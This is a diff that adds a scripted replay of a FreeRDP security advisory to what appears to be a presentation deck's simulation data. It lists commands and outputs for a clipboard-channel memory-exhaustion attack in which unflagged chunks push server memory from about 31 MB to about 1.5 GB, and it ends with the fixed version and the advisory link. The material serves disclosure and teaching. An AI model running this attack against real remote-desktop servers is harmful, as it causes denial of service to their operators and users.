@@ -1730,3 +1730,27 @@ Object.assign(window.DECK_SIMS, {
       "*https://github.com/lxc/incus/security/advisories/GHSA-4375-qwr5-8vjj" ] }
   ]
 });
+
+/* Replay for the FreeRDP advisory published 3 Dec, from its own PoC and
+   measurements. */
+Object.assign(window.DECK_SIMS, {
+
+  "GHSA-wr95-2j89-rj7q": [
+    { c: "rpm -q freerdp-server   # Fedora 44's shipped libs, not rebuilt", o: [
+      "freerdp-server-3.33.1-1.fc44" ] },
+    { c: "./v1srv 33911 server.crt server.key   # starts cliprdr like gnome-remote-desktop does", o: [
+      "[srv] listening",
+      "[srv] cliprdr server started rc=0" ] },
+    { c: "# SHOW_PROTOCOL channels skip the GHSA-xm53 check in WTSProcessChannelData()", o: [
+      "# ChannelPduTracker_poll() appends middle chunks with no total cap" ] },
+    { c: "./v1cli 33911 300000 c   # control: every 1600-byte chunk FIRST|LAST", o: [
+      "+480 MB sent, server RSS 30.9 MB" ] },
+    { c: "./v1cli 33911 300000     # attack: one FIRST, then chunks with no flags", o: [
+      "!480 MB sent, server RSS 494 MB" ] },
+    { c: "./v1cli 33911 1000000    # 1.6 GB", o: [
+      "!server RSS 1407 MB, peak 1537 MB: hit the 1.5G cgroup cap and went to swap",
+      "# memory only freed at disconnect: 21.2 MB" ] },
+    { c: "# fixed in FreeRDP 3.34.0", o: [
+      "*https://github.com/FreeRDP/FreeRDP/security/advisories/GHSA-wr95-2j89-rj7q" ] }
+  ]
+});
